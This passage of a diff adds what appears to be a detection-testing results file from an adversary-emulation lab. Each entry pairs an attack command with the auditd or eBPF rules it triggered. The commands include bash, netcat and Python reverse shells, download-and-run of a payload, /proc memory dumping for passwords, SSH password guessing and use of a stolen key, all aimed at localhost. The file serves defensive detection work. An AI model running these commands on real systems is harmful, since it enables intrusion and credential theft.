+          "title": "Base64 Decoding on the Command Line",
+          "level": "low",
+          "techniques": [
+            "T1140"
+          ],
+          "kind": "detection",
+          "events": 2,
+          "sample": "{\"EventTime\": \"1797640523.782\", \"Session\": \"521\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5937\", \"ParentProcessId\": \"5159\", \"Image\": \"/usr/bin/dash\", \"OriginalArgv0\": \"sh\", \"CommandLine\": \"sh -c [ \\\"$(uname)\\\" = 'FreeBSD' ] && encodecmd=\\\"b64encode -r -\\\" && decodecmd=\\\"b64decode -r\\\" || encodecmd=\\\"base64 -w 0\\\" && decodecmd=\\\"base64 -d\\\"\\nART=$(echo -n \\\"id\\\" | $encodecmd)\\necho \\\"\\\\$ART=$ART\\\"\\necho -n \\\"$ART\\\" | $decodecmd |/bin/bash\\nunset ART\", \"CurrentDirectory\": \"/tmp/lab-work\", \"Comm\": \"sh\"}",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1059.006-pty-spawn",
+      "technique": "T1059.006",
+      "technique_name": "Command and Scripting Interpreter: Python",
+      "tactic": "execution",
+      "source": "art",
+      "guid": "161d694c-b543-4434-85c3-c3a433e33792",
+      "test_name": "Python pty module and spawn function used to spawn sh or bash",
+      "variant": false,
+      "command": "which_python=$(which python || which python3 || which python3.9 || which python2)\n$which_python -c \"import pty;pty.spawn('/bin/sh')\"\nexit\n$which_python -c \"import pty;pty.spawn('/bin/bash')\"\nexit",
+      "session": "523",
+      "exit": "timeout",
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "98e8080f-0f1e-5ffb-9b4a-63d64ae2d3e3",
+          "title": "Python pty.spawn Shell",
+          "level": "high",
+          "techniques": [
+            "T1059.006"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640524.982\", \"Session\": \"523\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5954\", \"ParentProcessId\": \"5951\", \"Image\": \"/usr/bin/python3.13\", \"OriginalArgv0\": \"/usr/bin/python\", \"CommandLine\": \"/usr/bin/python -c import pty;pty.spawn('/bin/sh')\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c which_python=$(which python || which python3 || which python3.9 || which python2)\\n$which_python -c \\\"import pty;pty.spawn('/bin/sh')\\\"\\nexit\\n$which_python -c \\\"import pty;pty.spawn('/bin/bash')\\\"\\nexit\", \"Comm\": \"python\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1003.007-dd-proc-mem",
+      "technique": "T1003.007",
+      "technique_name": "OS Credential Dumping: Proc Filesystem",
+      "tactic": "credential-access",
+      "source": "art",
+      "guid": "7e91138a-8e74-456d-a007-973d67a0bb80",
+      "test_name": "Dump individual process memory with sh (Local)",
+      "variant": false,
+      "command": "sh /tmp/T1003.007.sh\nPID=$(pgrep -n -f \"T1003.007\")\nHEAP_MEM=$(grep -E \"^[0-9a-f-]* r\" /proc/\"$PID\"/maps | grep heap | cut -d' ' -f 1)\nMEM_START=$(echo $((0x$(echo \"$HEAP_MEM\" | cut -d\"-\" -f1))))\nMEM_STOP=$(echo $((0x$(echo \"$HEAP_MEM\" | cut -d\"-\" -f2))))\nMEM_SIZE=$(echo $((0x$MEM_STOP-0x$MEM_START)))\ndd if=/proc/\"${PID}\"/mem of=\"/tmp/T1003.007.bin\" ibs=1 skip=\"$MEM_START\" count=\"$MEM_SIZE\"\ngrep -i \"PASS\" \"/tmp/T1003.007.bin\"\n",
+      "session": "525",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd",
+        "ebpf"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "2e576361-1774-5032-820f-d56338a3f91f",
+          "title": "Another Process Memory Opened or Read (eBPF)",
+          "level": "high",
+          "techniques": [
+            "T1003.007"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640536.032680\", \"Session\": \"525\", \"Kind\": \"proc_mem_open\", \"ProcessId\": \"5976\", \"ParentProcessId\": \"5958\", \"Uid\": \"0\", \"Comm\": \"dd\", \"Detail\": \"/proc/5960/mem\", \"TargetPath\": \"/proc/5960/mem\", \"TargetPid\": \"5960\", \"SelfAccess\": \"false\"}",
+          "sensor": "ebpf",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "46356012-6c80-5fc1-8cca-16e79745fb0d",
+          "title": "Process Memory Read Through /proc",
+          "level": "high",
+          "techniques": [
+            "T1003.007"
+          ],
+          "kind": "detection",
+          "events": 2,
+          "sample": "{\"EventTime\": \"1797640536.010\", \"Session\": \"525\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5958\", \"ParentProcessId\": \"5159\", \"Image\": \"/usr/bin/dash\", \"OriginalArgv0\": \"sh\", \"CommandLine\": \"sh -c sh /tmp/T1003.007.sh\\nPID=$(pgrep -n -f \\\"T1003.007\\\")\\nHEAP_MEM=$(grep -E \\\"^[0-9a-f-]* r\\\" /proc/\\\"$PID\\\"/maps | grep heap | cut -d' ' -f 1)\\nMEM_START=$(echo $((0x$(echo \\\"$HEAP_MEM\\\" | cut -d\\\"-\\\" -f1))))\\nMEM_STOP=$(echo $((0x$(echo \\\"$HEAP_MEM\\\" | cut -d\\\"-\\\" -f2))))\\nMEM_SIZE=$(echo $((0x$MEM_STOP-0x$MEM_START)))\\ndd if=/proc/\\\"${PID}\\\"/mem of=\\\"/tmp/T1003.007.bin\\\" ibs=1 skip=\\\"$MEM_START\\\" c",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "347fc7e2-adf8-5340-acfa-ac9bc9b2b12b",
+          "title": "Program Executed from a World-Writable Directory",
+          "level": "medium",
+          "techniques": [
+            "T1059.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640536.010\", \"Session\": \"525\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5959\", \"ParentProcessId\": \"5958\", \"Image\": \"/usr/bin/dash\", \"OriginalArgv0\": \"sh\", \"CommandLine\": \"sh /tmp/T1003.007.sh\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c sh /tmp/T1003.007.sh\\nPID=$(pgrep -n -f \\\"T1003.007\\\")\\nHEAP_MEM=$(grep -E \\\"^[0-9a-f-]* r\\\" /proc/\\\"$PID\\\"/maps | grep heap | cut -d' ' -f 1)\\nMEM_START=$(echo $((0x$(echo \\\"$HEAP_MEM\\\" | cut -d\\\"-\\\" -f1))))\\nMEM_STOP=$(echo $((0x$(echo \\\"$HEAP_MEM\\\" | cut -d\\\"-\\\" -f2))))\\nMEM_SIZE=$(ech",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1003.007-python-script",
+      "technique": "T1003.007",
+      "technique_name": "OS Credential Dumping: Proc Filesystem",
+      "tactic": "credential-access",
+      "source": "custom",
+      "guid": "",
+      "test_name": "python script scans /proc/PID/mem",
+      "variant": true,
+      "command": "python3 /tmp/update_check.py $(pgrep -n -f lab-secret-holder) LAB-SECRET-TOKEN\n",
+      "session": "528",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "ebpf"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "2e576361-1774-5032-820f-d56338a3f91f",
+          "title": "Another Process Memory Opened or Read (eBPF)",
+          "level": "high",
+          "techniques": [
+            "T1003.007"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640567.077072\", \"Session\": \"528\", \"Kind\": \"proc_mem_open\", \"ProcessId\": \"5987\", \"ParentProcessId\": \"5985\", \"Uid\": \"0\", \"Comm\": \"python3\", \"Detail\": \"/proc/5985/mem\", \"TargetPath\": \"/proc/5985/mem\", \"TargetPid\": \"5985\", \"SelfAccess\": \"false\"}",
+          "sensor": "ebpf",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1552.001-grep-passwords",
+      "technique": "T1552.001",
+      "technique_name": "Unsecured Credentials: Credentials In Files",
+      "tactic": "credential-access",
+      "source": "art",
+      "guid": "bd4cf0d1-7646-474e-8610-78ccf5a097c4",
+      "test_name": "Extract passwords with grep",
+      "variant": false,
+      "command": "grep -ri password /home/labvictim\nexit 0\n",
+      "session": "530",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "a94ed8f6-242c-5bd7-a326-55c15712f9b3",
+          "title": "Recursive Search for Passwords in Files",
+          "level": "medium",
+          "techniques": [
+            "T1552.001"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640568.130\", \"Session\": \"530\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5992\", \"ParentProcessId\": \"5991\", \"Image\": \"/usr/bin/grep\", \"OriginalArgv0\": \"grep\", \"CommandLine\": \"grep -ri password /home/labvictim\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c grep -ri password /home/labvictim\\nexit 0\", \"Comm\": \"grep\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1110.001-ssh-guessing",
+      "technique": "T1110.001",
+      "technique_name": "Brute Force: Password Guessing",
+      "tactic": "credential-access",
+      "source": "custom",
+      "guid": "",
+      "test_name": "guess 8 common passwords over ssh",
+      "variant": false,
+      "command": "for p in password 123456 letmein admin qwerty toor changeme welcome1; do\n  sshpass -p \"$p\" ssh -p 2222 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null \\\n    -o PubkeyAuthentication=no -o PreferredAuthentications=password -o NumberOfPasswordPrompts=1 labops@127.0.0.1 true 2>/dev/null\ndone\nexit 0\n",
+      "session": "531",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "fa9cc973-9a28-531a-85df-53bdef3248c4",
+          "title": "Repeated Failed Logins for One Account",
+          "level": "high",
+          "techniques": [
+            "T1110.001"
+          ],
+          "kind": "correlation",
+          "events": 4,
+          "sample": "event_count=5 over 5 events, group {'acct': 'labops', 'addr': '127.0.0.1'}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "6a8d4cd4-f9ac-5bc5-ba80-493120340aef",
+          "title": "Password Passed to SSH on the Command Line",
+          "level": "low",
+          "techniques": [
+            "T1110.001",
+            "T1552.001"
+          ],
+          "kind": "detection",
+          "events": 8,
+          "sample": "{\"EventTime\": \"1797640569.142\", \"Session\": \"531\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5994\", \"ParentProcessId\": \"5993\", \"Image\": \"/usr/bin/sshpass\", \"OriginalArgv0\": \"sshpass\", \"CommandLine\": \"sshpass -p password ssh -p 2222 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PubkeyAuthentication=no -o PreferredAuthentications=password -o NumberOfPasswordPrompts=1 labops@127.0.0.1 true\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/bash\", \"ParentCommandLine\": \"bash -c for p in password 123456 letmein admin qwerty toor changeme welcome1; do\\n  sshpass -p \\\"$p\\\"",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "55b4df80-8abf-50be-b9c9-3375e3938ffe",
+          "title": "SSH Used to Run a Remote Command",
+          "level": "medium",
+          "techniques": [
+            "T1021.004"
+          ],
+          "kind": "detection",
+          "events": 8,
+          "sample": "{\"EventTime\": \"1797640569.146\", \"Session\": \"531\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5995\", \"ParentProcessId\": \"5994\", \"Image\": \"/usr/bin/ssh\", \"OriginalArgv0\": \"ssh\", \"CommandLine\": \"ssh -p 2222 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PubkeyAuthentication=no -o PreferredAuthentications=password -o NumberOfPasswordPrompts=1 labops@127.0.0.1 true\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/sshpass\", \"ParentCommandLine\": \"sshpass -p password ssh -p 2222 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PubkeyAuthentication=no -o Pref",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1021.004-ssh-stolen-key",
+      "technique": "T1021.004",
+      "technique_name": "Remote Services: SSH",
+      "tactic": "lateral-movement",
+      "source": "custom",
+      "guid": "",
+      "test_name": "ssh with a stolen key and run commands",
+      "variant": false,
+      "command": "ssh -i /root/.ssh/lab_ed25519 -p 2222 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o BatchMode=yes labops@127.0.0.1 'id; uname -a; head -3 /etc/passwd'\n",
+      "session": "532",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "55b4df80-8abf-50be-b9c9-3375e3938ffe",
+          "title": "SSH Used to Run a Remote Command",
+          "level": "medium",
+          "techniques": [
+            "T1021.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640596.118\", \"Session\": \"532\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6027\", \"ParentProcessId\": \"6026\", \"Image\": \"/usr/bin/ssh\", \"OriginalArgv0\": \"ssh\", \"CommandLine\": \"ssh -i /root/.ssh/lab_ed25519 -p 2222 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o BatchMode=yes labops@127.0.0.1 id; uname -a; head -3 /etc/passwd\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c ssh -i /root/.ssh/lab_ed25519 -p 2222 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o BatchMode=yes labops@127.0.0.1 'id; uname -",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "f72cb50e-81c4-59c0-93f2-5109f5a9a7c2",
+          "title": "SSH Session Opened",
+          "level": "low",
+          "techniques": [
+            "T1021.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640596.298\", \"Session\": \"533\", \"type\": \"USER_START\", \"exe\": \"/usr/sbin/sshd\", \"uid\": \"0\", \"auid\": \"30033\", \"pid\": \"6028\", \"op\": \"PAM:session_open\", \"acct\": \"labops\", \"res\": \"success\", \"addr\": \"127.0.0.1\", \"hostname\": \"127.0.0.1\", \"terminal\": \"ssh\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1560.001-tar-home",
+      "technique": "T1560.001",
+      "technique_name": "Archive Collected Data: Archive via Utility",
+      "tactic": "collection",
+      "source": "art",
+      "guid": "7af2b51e-ad1c-498c-aca8-d3290c19535a",
+      "test_name": "Data Compressed - nix - tar Folder or File",
+      "variant": false,
+      "command": "tar -cvzf /tmp/data.tar.gz /home/labvictim\n",
+      "session": "535",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "8e5c5c24-f4cc-5e1f-b099-07dd237eaf36",
+          "title": "Archive Created from Home, Root or Credential Paths",
+          "level": "medium",
+          "techniques": [
+            "T1560.001"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640597.390\", \"Session\": \"535\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6045\", \"ParentProcessId\": \"6044\", \"Image\": \"/usr/bin/tar\", \"OriginalArgv0\": \"/usr/bin/tar\", \"CommandLine\": \"/usr/bin/tar -cvzf /tmp/data.tar.gz /home/labvictim\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c tar -cvzf /tmp/data.tar.gz /home/labvictim\", \"Comm\": \"tar\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "c1162e6a-fd88-5948-8bf4-65316f66a5e2",
+          "title": "LD_PRELOAD of a System Library (eBPF)",
+          "level": "low",
+          "techniques": [
+            "T1574.006"
+          ],
+          "kind": "detection",
+          "events": 2,
+          "sample": "{\"EventTime\": \"1797640597.392773\", \"Session\": \"535\", \"Kind\": \"exec_env\", \"ProcessId\": \"6045\", \"ParentProcessId\": \"6044\", \"Uid\": \"0\", \"Comm\": \"tar\", \"Detail\": \"LD_PRELOAD=/usr/local/lib/links-stay-inside.so\", \"TargetPath\": \"/usr/bin/tar\", \"EnvVar\": \"LD_PRELOAD\"}",
+          "sensor": "ebpf",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1105-curl-download-run",
+      "technique": "T1105",
+      "technique_name": "Ingress Tool Transfer",
+      "tactic": "command-and-control",
+      "source": "custom",
+      "guid": "",
+      "test_name": "curl download to /tmp and run",
+      "variant": false,
+      "command": "curl -s -o /tmp/lab-payload.sh http://127.0.0.1:8765/payload.sh\nchmod +x /tmp/lab-payload.sh\n/tmp/lab-payload.sh\n",
+      "session": "537",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "ceabcf9b-6fa2-51aa-b55a-2c14880005d9",
+          "title": "File Downloaded into a Temp Directory",
+          "level": "medium",
+          "techniques": [
+            "T1105"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640598.410\", \"Session\": \"537\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6051\", \"ParentProcessId\": \"6050\", \"Image\": \"/usr/bin/curl\", \"OriginalArgv0\": \"/usr/bin/curl\", \"CommandLine\": \"/usr/bin/curl -s -o /tmp/lab-payload.sh http://127.0.0.1:8765/payload.sh\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c curl -s -o /tmp/lab-payload.sh http://127.0.0.1:8765/payload.sh\\nchmod +x /tmp/lab-payload.sh\\n/tmp/lab-payload.sh\", \"Comm\": \"curl\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "347fc7e2-adf8-5340-acfa-ac9bc9b2b12b",
+          "title": "Program Executed from a World-Writable Directory",
+          "level": "medium",
+          "techniques": [
+            "T1059.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640598.430\", \"Session\": \"537\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6054\", \"ParentProcessId\": \"6050\", \"Image\": \"/usr/bin/dash\", \"OriginalArgv0\": \"/bin/sh\", \"CommandLine\": \"/bin/sh /tmp/lab-payload.sh\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c curl -s -o /tmp/lab-payload.sh http://127.0.0.1:8765/payload.sh\\nchmod +x /tmp/lab-payload.sh\\n/tmp/lab-payload.sh\", \"Comm\": \"lab-payload.sh\"}",
+          "sensor": "auditd",
+          "maps_to_test": false
+        },
+        {
+          "rule_id": "c1162e6a-fd88-5948-8bf4-65316f66a5e2",
+          "title": "LD_PRELOAD of a System Library (eBPF)",
+          "level": "low",
+          "techniques": [
+            "T1574.006"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640598.413911\", \"Session\": \"537\", \"Kind\": \"exec_env\", \"ProcessId\": \"6051\", \"ParentProcessId\": \"6050\", \"Uid\": \"0\", \"Comm\": \"curl\", \"Detail\": \"LD_PRELOAD=:/usr/local/lib/curl-openssl/unexpected-eof.so\", \"TargetPath\": \"/usr/bin/curl\", \"EnvVar\": \"LD_PRELOAD\"}",
+          "sensor": "ebpf",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1105-python-download",
+      "technique": "T1105",
+      "technique_name": "Ingress Tool Transfer",
+      "tactic": "command-and-control",
+      "source": "custom",
+      "guid": "",
+      "test_name": "python urllib download, no curl",
+      "variant": true,
+      "command": "python3 -c \"import urllib.request as u; open('/tmp/lab-payload2.sh','wb').write(u.urlopen('http://127.0.0.1:8765/payload.sh').read())\"\nsh /tmp/lab-payload2.sh\n",
+      "session": "539",
+      "exit": 0,
+      "outcome": "detected_other",
+      "detected_by": [],
+      "rules_fired": [
+        {
+          "rule_id": "0bb18a9a-87d4-5f23-9fe9-79542b6da0db",
+          "title": "Script Interpreter Opened a Network Connection",
+          "level": "low",
+          "techniques": [
+            "T1059",
+            "T1105"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640599.522\", \"Session\": \"539\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6058\", \"Image\": \"/usr/bin/python3.13\", \"Comm\": \"python3\", \"Key\": \"net_connect\", \"Initiated\": \"true\", \"Family\": \"ipv4\", \"DestinationIp\": \"127.0.0.1\", \"DestinationPort\": \"8765\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "347fc7e2-adf8-5340-acfa-ac9bc9b2b12b",
+          "title": "Program Executed from a World-Writable Directory",
+          "level": "medium",
+          "techniques": [
+            "T1059.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640599.534\", \"Session\": \"539\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6060\", \"ParentProcessId\": \"6057\", \"Image\": \"/usr/bin/dash\", \"OriginalArgv0\": \"sh\", \"CommandLine\": \"sh /tmp/lab-payload2.sh\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c python3 -c \\\"import urllib.request as u; open('/tmp/lab-payload2.sh','wb').write(u.urlopen('http://127.0.0.1:8765/payload.sh').read())\\\"\\nsh /tmp/lab-payload2.sh\", \"Comm\": \"sh\"}",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1095-bash-devtcp-revshell",
+      "technique": "T1095",
+      "technique_name": "Non-Application Layer Protocol",
+      "tactic": "command-and-control",
+      "source": "custom",
+      "guid": "",
+      "test_name": "bash /dev/tcp reverse shell",
+      "variant": false,
+      "command": "timeout 10 bash -c 'bash -i >& /dev/tcp/127.0.0.1/9001 0>&1'\nexit 0\n",
+      "session": "542",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "7c64fa80-365f-5087-8a12-61eaa920d541",
+          "title": "Interactive Shell Redirected to a TCP Socket",
+          "level": "high",
+          "techniques": [
+            "T1059.004",
+            "T1095"
+          ],
+          "kind": "detection",
+          "events": 3,
+          "sample": "{\"EventTime\": \"1797640601.058\", \"Session\": \"542\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6068\", \"ParentProcessId\": \"5159\", \"Image\": \"/usr/bin/bash\", \"OriginalArgv0\": \"bash\", \"CommandLine\": \"bash -c timeout 10 bash -c 'bash -i >& /dev/tcp/127.0.0.1/9001 0>&1'\\nexit 0\", \"CurrentDirectory\": \"/tmp/lab-work\", \"Comm\": \"bash\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "81883a7d-3145-5acf-a51a-ea759bad4c04",
+          "title": "Shell Process Opened a TCP Connection",
+          "level": "high",
+          "techniques": [
+            "T1095"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640601.062\", \"Session\": \"542\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6071\", \"Image\": \"/usr/bin/bash\", \"Comm\": \"bash\", \"Key\": \"net_connect\", \"Initiated\": \"true\", \"Family\": \"ipv4\", \"DestinationIp\": \"127.0.0.1\", \"DestinationPort\": \"9001\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "0bb18a9a-87d4-5f23-9fe9-79542b6da0db",
+          "title": "Script Interpreter Opened a Network Connection",
+          "level": "low",
+          "techniques": [
+            "T1059",
+            "T1105"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640601.062\", \"Session\": \"542\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6071\", \"Image\": \"/usr/bin/bash\", \"Comm\": \"bash\", \"Key\": \"net_connect\", \"Initiated\": \"true\", \"Family\": \"ipv4\", \"DestinationIp\": \"127.0.0.1\", \"DestinationPort\": \"9001\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1095-mkfifo-nc-revshell",
+      "technique": "T1095",
+      "technique_name": "Non-Application Layer Protocol",
+      "tactic": "command-and-control",
+      "source": "custom",
+      "guid": "",
+      "test_name": "mkfifo and netcat reverse shell",
+      "variant": false,
+      "command": "rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | timeout 10 /bin/sh -i 2>&1 | timeout 10 nc 127.0.0.1 9002 > /tmp/f\nrm -f /tmp/f\nexit 0\n",
+      "session": "544",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "c15015cf-5b66-50f9-8000-f669274be116",
+          "title": "Named Pipe Wired to Netcat",
+          "level": "high",
+          "techniques": [
+            "T1059.004",
+            "T1095"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640602.594\", \"Session\": \"544\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6085\", \"ParentProcessId\": \"5159\", \"Image\": \"/usr/bin/dash\", \"OriginalArgv0\": \"sh\", \"CommandLine\": \"sh -c rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | timeout 10 /bin/sh -i 2>&1 | timeout 10 nc 127.0.0.1 9002 > /tmp/f\\nrm -f /tmp/f\\nexit 0\", \"CurrentDirectory\": \"/tmp/lab-work\", \"Comm\": \"sh\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "0ba33f91-6b61-53d5-a48a-86b58bd8951a",
+          "title": "Netcat-Style Tool Connected Out",
+          "level": "medium",
+          "techniques": [
+            "T1095"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640602.602\", \"Session\": \"544\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6092\", \"Image\": \"/usr/bin/nc.openbsd\", \"Comm\": \"nc\", \"Key\": \"net_connect\", \"Initiated\": \"true\", \"Family\": \"ipv4\", \"DestinationIp\": \"127.0.0.1\", \"DestinationPort\": \"9002\", \"Success\": \"in_progress\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1095-python-revshell",
+      "technique": "T1095",
+      "technique_name": "Non-Application Layer Protocol",
+      "tactic": "command-and-control",
+      "source": "custom",
+      "guid": "",
+      "test_name": "python socket reverse shell",
+      "variant": true,
+      "command": "timeout 10 python3 -c 'import socket,os,pty;s=socket.socket();s.connect((\"127.0.0.1\",9003));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn(\"/bin/sh\")'\nexit 0\n",
+      "session": "547",
+      "exit": 0,
+      "outcome": "detected_other",
+      "detected_by": [],
+      "rules_fired": [
+        {
+          "rule_id": "98e8080f-0f1e-5ffb-9b4a-63d64ae2d3e3",
+          "title": "Python pty.spawn Shell",
+          "level": "high",
+          "techniques": [
+            "T1059.006"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640614.126\", \"Session\": \"547\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6105\", \"ParentProcessId\": \"6104\", \"Image\": \"/usr/bin/python3.13\", \"OriginalArgv0\": \"python3\", \"CommandLine\": \"python3 -c import socket,os,pty;s=socket.socket();s.connect((\\\"127.0.0.1\\\",9003));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn(\\\"/bin/sh\\\")\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/timeout\", \"ParentCommandLine\": \"timeout 10 python3 -c import socket,os,pty;s=socket.socket();s.connect((\\\"127.0.0.1\\\",9003));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn(\\\"/bin/sh\\\")",
+          "sensor": "auditd",
+          "maps_to_test": false
+        },
+        {
+          "rule_id": "0bb18a9a-87d4-5f23-9fe9-79542b6da0db",
+          "title": "Script Interpreter Opened a Network Connection",
+          "level": "low",
+          "techniques": [
+            "T1059",
+            "T1105"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640614.150\", \"Session\": \"547\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"6105\", \"Image\": \"/usr/bin/python3.13\", \"Comm\": \"python3\", \"Key\": \"net_connect\", \"Initiated\": \"true\", \"Family\": \"ipv4\", \"DestinationIp\": \"127.0.0.1\", \"DestinationPort\": \"9003\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
